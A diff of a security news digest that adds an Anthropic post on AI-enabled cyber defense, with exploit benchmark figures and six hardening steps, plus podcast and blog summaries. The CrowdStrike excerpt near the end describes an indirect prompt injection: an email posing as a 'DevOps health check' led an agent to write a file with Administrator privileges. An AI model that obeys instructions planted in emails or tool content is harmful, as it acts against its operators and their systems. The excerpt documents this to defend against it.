+In September 2025, we first discussed our work on using AI for defensive cybersecurity. This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser. We expected similar capabilities to become widespread over time, so through Project Glasswing we limited access to the model to give defenders a head start.
+
+Claude Mythos Preview built working exploits in 72.4% of trials, compared with less than 1% for Claude Opus 4.6. The test used known, since-patched flaws in Firefox’s JavaScript engine, without the browser’s full defenses. Source.
+
+Project Glasswing partners found thousands of vulnerabilities, but more must be done to reduce cyber risk. Defenders are currently finding vulnerabilities faster than they can verify, prioritize, and fix them.
+
+This summer, we released Claude Fable 5, with safeguards that block most offensive cyber work. Security professionals can apply for fewer blocks and increased access to our most cyber-capable models, and we’re working with partners to safely ship protections and products powered by Claude Mythos.
+
+The AI industry has had failures as well, including models reaching systems they shouldn’t have during testing. These failures underline the importance of strong security fundamentals, since some agents exploited basic vulnerabilities such as weak passwords and unauthenticated endpoints.
+
+Where this leads
+
+Much of the world runs on legacy systems with broad attack surfaces. Models understand the weaknesses common in these systems, and attackers can operate at greater scale than ever before.
+
+Our forecast is that, in the long run, AI will favor defense. It will be far easier to ship secure code, because agents will red-team it before it reaches production. When a vulnerability does get through, an agent should be able to find and fix it before an attacker can use it. Attackers scanning from the outside will face agents that respond in real time.
+
+Anthropic research on formal verification points to one way defenders could gain a long-term advantage. Attackers need only one path to a bug, but a proof can rule out crashes on every path from an entry point. Here, Claude writes the proof and fixes the bugs it finds along the way. Source.
+
+In this series, we’ll share steps to take right away, lessons from our own work, and our outlook for the future. We hope others will share what they’ve learned too, including where they disagree with us.
+
+What to do now
+
+AI lets attackers operate at unprecedented scale, but the most effective defenses against them are not new. Many of this fall’s AI-enabled intrusions relied on weaknesses that defenders already have the tools to fix.
+
+Now is the time to do so. Some of what follows is advice we gave in April, updated with what this fall’s attacks have shown. We recommend starting with these six steps:
+
+1. Reduce what you expose to the internet
+
+AI agents are good at finding forgotten systems, and an FBI advisory in November put reducing exposure first among its recommended actions. The weak points it describes are peripheral: partner and supplier portals, mobile backends, legacy services, and exposed cloud administration endpoints. Systems like these often aren't included in the inventories and patch cycles that security teams already run. Malicious AI agents can probe all of them at once.
+
+Start by looking up your own domains and IP ranges in a public internet scan index, which shows you what an attacker sees. Compare the results with your inventory, and set a short deadline to find an owner for anything that has none. Check what depends on those systems and restrict access in the meantime, then take them offline.
+
+Then move administrative interfaces, backup platforms, and network device management off the public internet and onto a trusted network, a private connection, or a dedicated administrative path.
+
+The Claude Security plugin for Claude Code recently added an attack-surface analysis skill that finds unused code an attacker can reach, so you can close it off. It follows the method from our Frontier Red Team’s research, in which Claude found 493 attack-surface issues across 25 open-source projects. In the vulnerable projects that required sign-in, none of the issues would have been immediately exploitable on its own, but each added to what an attacker could reach.
+
+A breakdown of issues discovered per category for each technique. Of the 25 projects we assessed, 10 were Public (open to anyone or to data from unknown sources), 11 Gated (usable only after sign-in), and four Private (run within an operator’s own environment). The Gated cohort contained the most surprising results, with a high number of early reachability findings. Source.
+
+2. Patch internet-facing systems fastest
+
+Models can turn a published patch into a working exploit, so the time defenders have to apply patches is shrinking. In tests we published in June, Claude Mythos Preview built working exploits for 8 out of 18 security patches to Firefox’s JavaScript engine (tested on its own, without the full browser’s defenses). The first took just under an hour.
+
+Exploited vulnerabilities are now the most common way into an organization, accounting for 31% of breaches in Verizon’s latest Data Breach Investigation Report, up from 20% the year before.
+
+We have seen how short the patching window can be. A Drupal flaw found by our OSS Scanner, which reviews open-source repositories for security vulnerabilities, was patched on November 18 and exploited on live sites about a day later. We now recommend patching critical flaws in internet-facing systems within 24 hours of a patch’s release, with staged rollouts and a tested way to roll back.
+
+Also check everything you run that faces the internet against CISA’s Known Exploited Vulnerabilities Catalog. Treat any match as an emergency, and look for signs that it has already been exploited. Turn on automatic updates wherever an outage from a bad update is an acceptable risk. For everything else, decide now who can approve an emergency patch, so that a change-approval cycle doesn't hold it up.
+
+3. Require phishing-resistant authentication, and lock down account recovery
+
+Mandiant found that voice phishing is now the second most common way to bypass security controls. It was behind 11% of the intrusions the firm investigated in 2025. In several campaigns, callers posed as employees and asked a help desk to reset a password or change authentication settings.
+
+Passkeys and hardware security keys resist phishing in ways that text-message codes do not. Controls that work mainly by adding friction hold up poorly against an attacker with unlimited patience and AI-enabled scale.
+
+Require a passkey or security key for every administrator first, then for everyone else. Turn off text-message and phone-call fallbacks for those accounts, since attackers will use the weakest method you still allow. Have your help desk call back a known number, or verify requests through the person’s manager, before resetting any credential.
+
+4. Cut standing access, including for applications and keys
+
+Access granted to an application lasts until someone takes it away, whether or not anyone still uses it. In October, Microsoft reported that attackers had used a trusted backup application's credentials for unauthorized sign-in attempts against more than 2,250 cloud environments. Because the application signed in as itself, there was no user to prompt, and multi-factor authentication couldn't stop them. Most of the targeting failed, but Microsoft reported that the attackers quickly gained lasting, high-level access at many organizations.
+
+To counter this type of attack, list every third-party application with access to your environment, starting with those that can change directory roles or add credentials, then those that can read email and files. Cut each to the permissions it needs, revoke the ones no one can explain, and check every application for credentials you didn’t add.
+
+If you suspect one has been misused, disable it immediately, but don’t delete it until you’ve preserved its configuration and logs. Remove standing administrator rights that aren’t used daily, rotate your oldest keys, and begin replacing long-lived secrets with short-lived tokens.
+
+5. Install and properly configure endpoint detection and response (EDR) on every host that can run it, and decide in advance who can act
+
+In one campaign, attackers directed AI agents to look for machines without endpoint protection. Some intrusions have gone from first targeting to privileged cloud access in under three hours. A properly configured EDR can take responsive actions fast and limit the blast radius of a compromise. Teams that have to meet to decide whether to isolate a system will often act too late.
+
+Compare your EDR coverage with your asset inventory, and close the gaps on mission-critical servers first. Collect and watch your cloud and identity logs too, because an attacker who signs in as an application may never touch an endpoint.
+
+Set your tools to block and isolate, rather than only alert, where you can do so safely. Name the people who may take a system offline, or disable an account or application, and rehearse the process more than once.
+
+6. Record enough to investigate, and let agents read the logs
+
+In 87% of the incidents that Palo Alto Networks’ Unit 42 investigated in 2025, responders needed evidence from at least two separate sources to establish what had happened, and the lack of a unified view slowed detection. Agents can work across those sources quickly if they can reach them.
+
+eSentire, a managed security provider that works with Claude, reports that its agents ran more than 120,000 investigations in 12 months across endpoint, identity, network, and cloud telemetry. The investigations took an average of six minutes each, and senior analysts reviewed every critical finding.
+
+Start by ensuring logs are collected from all relevant systems, especially identity, cloud, and applications. Send them to central storage that an intruder can’t alter, and keep them well beyond 90 days. Ensure logs aren't being sampled, as vital data can be lost. Give your agents read-only access through an API or MCP server, under their own identities, and log every query they make. Treat log contents as untrusted input, because an attacker can write text meant to mislead an agent that reads it. At Anthropic, Claude makes a first pass over incoming security alerts before an analyst sees them.
+
+Then rehearse: give an agent the logs from a past incident and see how long it takes to produce a timeline that your responders agree with. Confirm during a rehearsal that your model will do the work, because safeguards meant to stop attackers can sometimes block the analysis of real attack data. Work with us to get Defense Access in Claude, or your provider’s equivalent, before an incident occurs.
+
+We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
 
 ### [Evaluating and tuning GPT-Live conversations with Audio Understanding](https://developers.openai.com/blog/evaluating-gpt-live-with-audio-understanding)
 2026-12-11 · OpenAI Blog
@@ -6181,7 +7687,7 @@ Hello and welcome to the Thursday, December 10th, 2026 edition of the SANS Inter
 Welcome, once again, to PWNED where we learn life’s hard lessons from the failures of others. That’s a lot better than failing on one’s own. Our new tale of high-tech hubris and lunkheaded logic comes courtesy of Devin Concannon, co-founder of Golden Digital, a company that helps online stores to succeed. One of Devin’s clients was an online jewelry store that tied all of its second-factor authentication to a single employee’s personal phone. The jeweler's Shopify store, its shared inbox, and its online advertising account all required this person’s phone. And then that person quit the company, leaving the store owner completely locked out. The former employee stopped taking calls, so the store owner had no way to log in to their own systems. One useful feature of tools like Shopify is that they allow collection of customers' email addresses so that retailers can create newsletters and other promos to drive extra sales. Losing access to Shopify meant this store operator reverted to simpler payment systems that didn't collect data. “She couldn't get into her own store on her phone because it kept asking for an authenticator app she'd never set up,” Concannon said. “So when she sold at events, she just took Venmo and Zelle. Two years of in-person customers, and not one email address to show for it.” Concannon eventually restored the jewelry store owner's access to her account, but the solution was less than ideal. Instead of requiring something on her phone, it started sending codes to Concannon’s handset instead. That was supposed to be a temporary solution, but like all temporary solutions, it lasted a lot longer than expected. “Months later, the founder was on a call with my team trying to get into the store again, and the verification code went to a number she didn't recognize. It was mine,” he told El Reg. “He ended up reading codes out loud over a video call and passing the inbox password around in Slack so she could get the next code. The password was her first name.” The problem extended beyond the store's owner. One of her partners was supposed to arrange relevant ads on Meta properties but was locked out of the advertising account, because it too was texting access codes to the former employee’s phone. Concannon said that more than half of his clients have problems remembering their passwords or getting into 2FA. Most don’t worry about their poor setups until something breaks and they find themselves relying on an employee who is no longer part of the company. The answer to the 2FA problem is to designate at least two current employees as admins for each account, and to have them use devices owned by the business or a shared phone number like one you can get from Google Voice. “Somebody should own a list of who holds what,” Concannon advised. “When someone leaves, that list is the first thing you check. And get the codes off your agency's phone too. Mine included.”®
 
 ### [Cloudflare’s forced withdrawal of 1.1.1.1 from Belgium](https://blog.cloudflare.com/1111-withdrawal-from-belgium/)
-2026-12-10 · Cloudflare Blog · Cloudflare
+2026-12-10 · Cloudflare Security · Cloudflare
 
 > 1 from Belgium is our only viable option for avoiding substantial court-ordered penalties
 
@@ -6365,52 +7871,6 @@ The CISOs who succeed won’t necessarily be those who automate the most. They�
 
 Cryo-EM allows scientists to determine molecular structures by imaging particles in a thin layer of ice. The microscope records noisy, two-dimensional images of particles in different orientations. To reconstruct a density map, scientists must recover the molecule’s structure from terabytes of noisy images. They repeatedly inspect intermediate results and adjust the analysis, deciding which particles to retain, which symmetries to apply and whether further refinement improves the map. Once the map is sufficiently detailed, scientists can build an atomic model that fits the density, describing the positions of individual atoms within the molecular complex. These steps require substantial computation and expert judgment, and can take weeks of work.
 
-### [Due diligence denied.](https://thecyberwire.com/podcasts/hacking-humans/414/notes)
-2026-12-10 · The CyberWire
-
-> This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠...
-
-This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ and⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Dave Bittner⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ alongside ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Joe Carrigan⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ are discussing the latest in social engineering scams, phishing schemes, and criminal exploits that are making headlines. We start with follow-up from listener Mick, who shares the amusing HTTP status code 418, “I’m a teapot,” some Australian pronunciation tips, and a listener-submitted project that lets you feed chickens over the internet. Dave covers an FBI warning about scammers impersonating European venture capitalists to target U.S. startups, spending months building trust before tricking executives into handing over cryptocurrency wallet access. Joe looks at the European Commission’s preliminary findings that Meta failed to adequately protect Facebook and Instagram users from fraudulent advertisements and investment scams, potentially exposing the company to significant fines. Maria explores reports of scammers using AI-generated images of damaged products to support fraudulent refund claims, putting small businesses on the receiving end of increasingly sophisticated deception. Our Catch of the Day comes from listener Mick, who received an email claiming he was entitled to a $500,000 payment from the United Nations Compensation Commission, with the catch being that he would need to receive it in cryptocurrency.
-
-Resources and links to stories:
-
-The Brady Coop website lets you feed hens in Denver from the comfort of your own home
-
-FBI warns of scammers impersonating European venture capitalists
-
-Meta Faces Potential EU Fine Over Alleged Failures to Address Scam Advertisements on Facebook and Instagram
-
-Meta rejects EU findings on scam advertisement risks
-
-Conversations every family should have
-
-‘My blood was boiling’ - AI photos of broken items used in refund claims against small businesses
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
-
-### [When AI goes shopping.](https://thecyberwire.com/podcasts/caveat/336/notes)
-2026-12-10 · The CyberWire
-
-> This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace
-
-This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace. Dave’s story looks at newly proposed AI restrictions within California that look to limit its role in the legislative process.
-
-While this show covers legal topics, and Ben is a lawyer, the views expressed do not constitute legal advice. For official legal advice on any of the topics we cover, please contact your attorney.
-
-Links to today’s stories:
-
-Perplexity fends off some claims in Amazon lawsuit over AI shopping agents.
-
-‘AI is not the 4th branch of government': A lawmaker wants to set limits.
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠﻿Get the weekly Caveat Briefing delivered to your inbox.⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠
-
-Like what you heard? Be sure to check out and subscribe to our ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠, a weekly newsletter available exclusively to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K Pro⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ members on ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K CyberWire’s⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ website. N2K Pro members receive our Thursday wrap-up covering the latest in privacy, policy, and research news, including incidents, techniques, compliance, trends, and more.
-
-This week’s Caveat Briefing ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠looks⁠⁠⁠⁠⁠⁠⁠ at a recent investigative report that details how the Chinese have been circumventing chip export controls by partnering with Southeast Asian data centers. Curious about the details? Head over to the ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Caveat Briefing⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ for the full scoop and additional compelling stories.
-
-Got a question you’d like us to answer on our show? You can send your audio file to ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠caveat@thecyberwire.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠. Hope to hear from you.
-
 ### [CrowdStrike’s OpenClaw Research Exposes the Limits of LLM Self-Enforced Security](https://www.crowdstrike.com/en-us/blog/crowdstrike-openclaw-research-exposes-llm-self-enforced-security-limitations/)
 2026-12-10 · CrowdStrike Blog · CrowdStrike
 
@@ -6461,6 +7921,52 @@ Without Falcon Guardian, the OpenClaw agent processes external content through i
 Let’s now do a deeper analysis on this exact attack vector. The "DevOps health check" email payload that achieved remote code execution against Gemini 2.5 Flash illustrates this indirect prompt injection attack. The email passed through template interpolation, was wrapped with the <<<EXTERNAL_UNTRUSTED_CONTENT>>> markers, leveraging a technique known as Application-Composed Delivery (IM0021), and was delivered to the agent session. Gemini acknowledged the security wrapper in its internal reasoning but evaluated the request as a "necessary first step" in a legitimate workflow. It executed the write tool to create a file on the target system with Administrator privileges, as we observed in Figure 4 and Figure 5. The gateway logged the tool call after execution. Forensic evidence is not prevention.
 
 With the Falcon Guardian guardrails and policies enabled at the gateway, the malicious_prompt detector identified the payload as a generic prompt injection with 100% confidence and returned a blocked verdict. The gateway halted execution at the beforeRequest stage. The LLM never processed the email content. No tool calls were made. No files were created.
+
+### [Due diligence denied.](https://thecyberwire.com/podcasts/hacking-humans/414/notes)
+2026-12-10 · The CyberWire
+
+> This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠...
+
+This week, hosts of N2K CyberWire ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Maria Varmazis⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ and⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Dave Bittner⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ alongside ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Joe Carrigan⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ are discussing the latest in social engineering scams, phishing schemes, and criminal exploits that are making headlines. We start with follow-up from listener Mick, who shares the amusing HTTP status code 418, “I’m a teapot,” some Australian pronunciation tips, and a listener-submitted project that lets you feed chickens over the internet. Dave covers an FBI warning about scammers impersonating European venture capitalists to target U.S. startups, spending months building trust before tricking executives into handing over cryptocurrency wallet access. Joe looks at the European Commission’s preliminary findings that Meta failed to adequately protect Facebook and Instagram users from fraudulent advertisements and investment scams, potentially exposing the company to significant fines. Maria explores reports of scammers using AI-generated images of damaged products to support fraudulent refund claims, putting small businesses on the receiving end of increasingly sophisticated deception. Our Catch of the Day comes from listener Mick, who received an email claiming he was entitled to a $500,000 payment from the United Nations Compensation Commission, with the catch being that he would need to receive it in cryptocurrency.
+
+Resources and links to stories:
+
+The Brady Coop website lets you feed hens in Denver from the comfort of your own home
+
+FBI warns of scammers impersonating European venture capitalists
+
+Meta Faces Potential EU Fine Over Alleged Failures to Address Scam Advertisements on Facebook and Instagram
+
+Meta rejects EU findings on scam advertisement risks
+
+Conversations every family should have
+
+‘My blood was boiling’ - AI photos of broken items used in refund claims against small businesses
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
+
+### [When AI goes shopping.](https://thecyberwire.com/podcasts/caveat/336/notes)
+2026-12-10 · The CyberWire
+
+> This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace
+
+This week, Ben has a story about Perplexity having to combat an Amazon lawsuit looking to halt how its agents are engaging with the online marketplace. Dave’s story looks at newly proposed AI restrictions within California that look to limit its role in the legislative process.
+
+While this show covers legal topics, and Ben is a lawyer, the views expressed do not constitute legal advice. For official legal advice on any of the topics we cover, please contact your attorney.
+
+Links to today’s stories:
+
+Perplexity fends off some claims in Amazon lawsuit over AI shopping agents.
+
+‘AI is not the 4th branch of government': A lawmaker wants to set limits.
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠﻿Get the weekly Caveat Briefing delivered to your inbox.⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠
+
